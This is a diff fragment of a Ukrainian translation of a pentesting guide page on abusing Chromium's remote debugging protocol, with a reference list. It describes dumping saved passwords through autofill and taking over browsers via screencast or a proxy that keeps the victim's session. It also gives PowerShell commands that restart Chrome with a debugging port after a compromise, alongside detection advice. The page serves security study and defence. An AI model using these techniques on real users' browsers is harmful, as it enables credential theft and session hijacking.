+Команда `saved-passwords dump` іде далі: вона відкриває справжню сторінку збереженого облікового запису, фокусує поле облікових даних, вибирає вбудовану підказку автозаповнення за допомогою подій введення CDP і зчитує заповнені значення. Джерело/порт/шлях мають точно відповідати області збереженого пароля; видимий режим — надійний варіант за замовчуванням, оскільки спливаюче вікно з підказками є власним інтерфейсом браузера.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Для взаємодії в реальному часі `browser-takeover screencast` транслює кадри та надсилає введення справжній цілі (зокрема у фоновому режимі або режимі поза екраном). Натомість `browser-takeover proxy` локально приймає HTTP і HTTPS `CONNECT` та виконує upstream-запити через приховані цілі Chrome, використовуючи фонові вкладки, якщо приховані цілі недоступні; це зберігає мережевий контекст/контекст автентифікації жертви, але менш точно відтворює складні клієнтські застосунки, оскільки браузер оператора відображає отриманий вміст.<sup>[[17]](#references)[[18]](#references)</sup>
+Для взаємодії в реальному часі `browser-takeover screencast` передає кадри та надсилає введені дані реальній цілі (зокрема у фоновому режимі або поза екраном). `browser-takeover proxy` натомість локально приймає HTTP- і HTTPS-запити `CONNECT` та надсилає запити до зовнішніх ресурсів через приховані цілі Chrome, а якщо приховані цілі недоступні — переходить до фонових вкладок; це зберігає мережевий контекст і контекст автентифікації жертви, але менш точно відтворює роботу складних клієнтських застосунків, оскільки вміст відповіді відображає браузер оператора.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Для виявлення не покладайтеся лише на телеметрію командного рядка `--remote-debugging-*`: також зіставляйте незвичні дескриптори й операції з пам’яттю процесів браузера (`PROCESS_VM_OPERATION`, `PROCESS_VM_WRITE`, створення потоків), DLL injection і неочікувані loopback-сокети прослуховування, власниками яких є Chrome/Edge.<sup>[[15]](#references)</sup>
+Для виявлення не покладайтеся лише на телеметрію командного рядка `--remote-debugging-*`: також зіставляйте незвичні дескриптори й операції з пам’яттю у процесах браузера (`PROCESS_VM_OPERATION`, `PROCESS_VM_WRITE`, створення потоків), впровадження DLL і несподівані сокети прослуховування loopback, власником яких є Chrome/Edge.<sup>[[15]](#references)</sup>
 
-### Post-Exploitation
+### <span class="translation-source-anchor" id="post-exploitation"></span>Після експлуатації
 
-У реальному середовищі й **після компрометації** ПК користувача, який використовує браузер на базі Chromium, історично застосовували такий метод: перезапускали браузер із увімкненим налагодженням і перенаправляли loopback-порт. Це може відкрити стан браузера жертви у продуктах/збірках, які досі приймають вибраний профіль, але Chrome 136+ не дозволить цього для стандартного каталогу даних.<sup>[[7]](#references)[[14]](#references)</sup>
+У реальному середовищі, **після компрометації** ПК користувача, який використовує браузер на основі Chromium, історично застосовували техніку перезапуску браузера з увімкненим налагодженням і перенаправленням порту loopback. Це може розкрити стан перегляду вебсторінок жертви у продуктах/збірках, які досі приймають вибраний профіль, але Chrome 136+ не застосовуватиме цей спосіб до стандартного каталогу даних.<sup>[[7]](#references)[[14]](#references)</sup>
 
-Оригінальну команду перезапуску наведено нижче для старіших/версійно-залежних цілей. Друга команда — підтримуваний спосіб для поточного Chrome, але вона створює ізольований профіль замість повторного відкриття звичайного автентифікованого стану жертви.<sup>[[7]](#references)[[14]](#references)</sup>
+Нижче наведено початкову команду перезапуску для старіших або версійно-залежних цілей. Друга команда — підтримуваний спосіб для актуального Chrome, але вона створює ізольований профіль замість повторного відкриття звичайного автентифікованого сеансу жертви.<sup>[[7]](#references)[[14]](#references)</sup>
 
 ```powershell
 # Historical: verify whether the target actually honors it
@@ -258,25 +258,25 @@ Start-Process "Chrome" "--remote-debugging-port=9222 --restore-last-session"
 Start-Process "Chrome" "--remote-debugging-port=9222 --user-data-dir=$env:TEMP\chrome-cdp"
 ```
 
-Для специфічних для macOS технік повторного запуску Chromium, розширень і CDP див. [macOS Chromium Injection](../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md).
+Про специфічні для macOS методи перезапуску Chromium, роботи з розширеннями та CDP див. [Впровадження коду в Chromium у macOS](../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md).
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [HackTheBox - Multimaster (IppSec)](https://www.youtube.com/watch?v=iwR746pfTEc&t=6345s)
-- [2] [taviso/cefdebug - Інструмент для перевірки та експлуатації налагоджувача CEF/Chromium](https://github.com/taviso/cefdebug)
-- [3] [CVE-2019-1414: Віддалене виконання коду у Visual Studio Code через налагоджувач Chrome DevTools](https://iwantmore.pizza/posts/cve-2019-1414.html)
-- [4] [Посібник із налагодження Node.js — Початок роботи](https://nodejs.org/learn/getting-started/debugging)
+- [1] [HackTheBox — Multimaster (IppSec)](https://www.youtube.com/watch?v=iwR746pfTEc&t=6345s)
+- [2] [taviso/cefdebug — інструмент для перевірки й експлуатації налагоджувача CEF/Chromium](https://github.com/taviso/cefdebug)
+- [3] [CVE-2019-1414: віддалене виконання коду у Visual Studio Code через налагоджувач Chrome DevTools](https://iwantmore.pizza/posts/cve-2019-1414.html)
+- [4] [Посібник із налагодження Node.js — початок роботи](https://nodejs.org/learn/getting-started/debugging)
 - [5] [Протокол Chrome DevTools](https://chromedevtools.github.io/devtools-protocol/)
-- [6] [Звіт corCTF 2021 — saasme (Larry Yuan)](https://larry.science/post/corctf-2021/#saasme-2-solves)
-- [7] [Post-Exploitation: Зловживання функцією налагодження Chrome для віддаленого спостереження за сеансами перегляду та керування ними](https://embracethered.com/blog/posts/2020/chrome-spy-remote-control/)
-- [8] [CVE-2021-38112: Віддалене виконання коду в AWS WorkSpaces](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/)
-- [9] [Ти зі мною розмовляєш? — RCE у WebDriver через DNS rebinding і CDP (STAR Labs)](https://starlabs.sg/blog/2021/04-you-talking-to-me/)
-- [10] [Протидія WebDriver — від бота до RCE](https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148)
-- [11] [Проблема 773 у Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=773)
-- [12] [Проблема 1742 у Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1742)
-- [13] [Проблема 1944 у Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1944)
+- [6] [Розбір corCTF 2021 — saasme (Larry Yuan)](https://larry.science/post/corctf-2021/#saasme-2-solves)
+- [7] [Постексплуатація: зловживання функцією налагодження Chrome для віддаленого спостереження за сеансами перегляду вебсторінок і керування ними](https://embracethered.com/blog/posts/2020/chrome-spy-remote-control/)
+- [8] [CVE-2021-38112: віддалене виконання коду в AWS WorkSpaces](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/)
+- [9] [Ти зі мною говориш? Віддалене виконання коду через WebDriver за допомогою DNS rebinding і CDP (STAR Labs)](https://starlabs.sg/blog/2021/04-you-talking-to-me/)
+- [10] [Протидія WebDriver — від бота до віддаленого виконання коду](https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148)
+- [11] [Задача 773 Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=773)
+- [12] [Задача 1742 Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1742)
+- [13] [Задача 1944 Google Project Zero (трекер помилок Chromium)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1944)
 - [14] [Зміни перемикачів віддаленого налагодження для підвищення безпеки — Chrome для розробників](https://developer.chrome.com/blog/remote-debugging-port)
 - [15] [Впровадження CDP у запущений браузер Edge: детальний огляд інструментування браузера під час виконання](https://deathflamingo.com/blog/cdp_enabler/)
 - [16] [kingofthenops/CDP-Enable-BOF](https://github.com/kingofthenops/CDP-Enable-BOF)
